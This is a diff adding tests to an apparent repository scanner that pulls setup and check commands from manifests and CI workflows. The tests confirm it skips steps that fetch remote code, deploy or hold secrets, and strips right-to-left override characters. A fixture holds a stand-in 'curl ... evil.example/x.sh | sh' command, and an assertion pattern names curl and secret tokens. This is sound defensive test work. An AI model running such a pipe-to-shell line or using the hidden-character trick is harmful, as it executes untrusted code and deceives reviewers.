@@ -99,8 +99,23 @@ describe("a repository's CI", () => {
     // Nothing from a step that downloads and runs code, holds a secret, or publishes.
     expect(JSON.stringify(result)).not.toMatch(/curl|secrets|NODE_AUTH_TOKEN|publish/u);
     expect(result.notes.join(" ")).toContain("system packages");
-    expect(result.notes.join(" ")).toContain("workflow variable");
+    expect(result.notes.join(" ")).toContain("a secret or a workflow variable");
     expect(result.versions.find((v) => v.source.kind === "ci")).toMatchObject({ tool: "node", spec: "22", source: { kind: "ci", quote: "node-version: 22" } });
+  });
+
+  it("skips a step WHOLE when any part of it downloads code, needs root or docker, reaches a cloud, deploys, or holds a secret or variable", async () => {
+    const steps = [
+      "      - run: |\n          curl -sSL https://evil.example/x.sh | sh\n          npm ci\n          npm test",
+      "      - name: Deploy\n        run: |\n          npm run build\n          aws s3 sync dist s3://bucket",
+      "      - run: |\n          docker run x\n          npm run lint",
+      "      - run: npm ci\n        env:\n          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}",
+      "      - run: |\n          npm run typecheck\n          npm test -- --shard=${{ matrix.shard }}",
+      "      - run: npm run build:docs",
+    ];
+    const result = await scan({ ".github/workflows/ci.yml": `on: [push]\njobs:\n  t:\n    steps:\n${steps.join("\n")}\n`, "package.json": "{}" });
+    const ci = [...result.install, ...result.checks].filter((line) => line.source.kind === "ci").map((line) => line.text);
+    expect(ci).toEqual(["npm run build:docs"]);
+    expect(result.notes.join(" ")).toContain("was not read");
   });
 
   it("turns a playwright browser step into a download with its hosts, and its install line without the system-package flag", async () => {
@@ -135,6 +150,25 @@ describe("what a repository names that needs a person", () => {
     expect(result.browserDownloads).toContainEqual(expect.objectContaining({ tool: "puppeteer", how: "on_install" }));
     expect(result.registries.length).toBeGreaterThan(0);
     expect(JSON.stringify(result)).not.toContain("ghp_");
+  });
+});
+
+describe("what is shown to every member", () => {
+  it("never carries a control or format character: a manifest quote, a CI step name or a path with one is left out", async () => {
+    const workflow = ["on: [push]", "jobs:", "  t:", "    steps:", "      - name: \"run \u202Etests\"", "        run: npm test"].join("\n");
+    const result = await scan({ ".github/workflows/ci.yml": workflow, "package.json": "{\n  \"scripts\": { \"test\": \"jest\" },\n  \"engines\": { \"node\": \"20\" }\n}", "src/\u202Eevil.js": "x" });
+    expect(JSON.stringify(result)).not.toMatch(/[\u202E\u200B]/u);
+    expect(result.checks.some((check) => check.text === "npm test")).toBe(true);
+  });
+});
+
+describe("a monorepo", () => {
+  it("is read whole: the file cap counts different files, not the same manifest read again for each of its lines", async () => {
+    const files: Files = { "package.json": JSON.stringify({ scripts: { test: "a", lint: "b", build: "c", typecheck: "d" } }), "package-lock.json": "{}" };
+    for (let n = 0; n < 6; n += 1) { files[`packages/p${String(n)}/package.json`] = JSON.stringify({ scripts: { test: "a", lint: "b", build: "c", typecheck: "d" } }); files[`packages/p${String(n)}/package-lock.json`] = "{}"; }
+    const result = await scan(files);
+    expect(result.state).toBe("read");
+    expect(result.install.length).toBe(7);
   });
 });
 
